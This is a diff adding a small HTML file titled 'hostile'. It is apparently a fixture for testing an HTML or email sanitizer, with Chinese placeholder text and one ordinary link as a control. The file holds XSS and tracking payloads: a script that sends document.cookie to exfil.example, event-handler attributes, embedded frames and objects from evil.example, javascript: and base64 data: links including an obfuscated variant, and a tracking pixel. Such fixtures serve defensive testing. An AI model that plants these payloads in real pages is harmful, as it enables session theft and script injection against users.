@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>hostile</title>
+<style>body { background: url("https://css-tracker.example/bg.png") }</style>
+</head>
+<body onload="boot()">
+<p onclick="steal()">正文第一段</p>
+<script>window.evil = fetch("https://exfil.example/" + document.cookie);</script>
+<iframe src="https://evil.example/frame">iframe 回退内容</iframe>
+<object data="https://evil.example/x.swf">object 回退内容</object>
+<embed src="https://evil.example/x.swf">
+<svg onload="alert(1)"><circle r="1"/></svg>
+<img src="https://tracker.example/open.gif" width="1" height="1" alt="">
+<img src="cid:logo@example.com" alt="logo">
+<a href="javascript:alert(1)">点我</a>
+<a href="java&#x09;script:alert(2)">点我2</a>
+<a href="data:text/html;base64,PHNjcmlwdD4=">点我3</a>
+<a href="https://example.com/doc">正常链接</a>
+</body>
+</html>
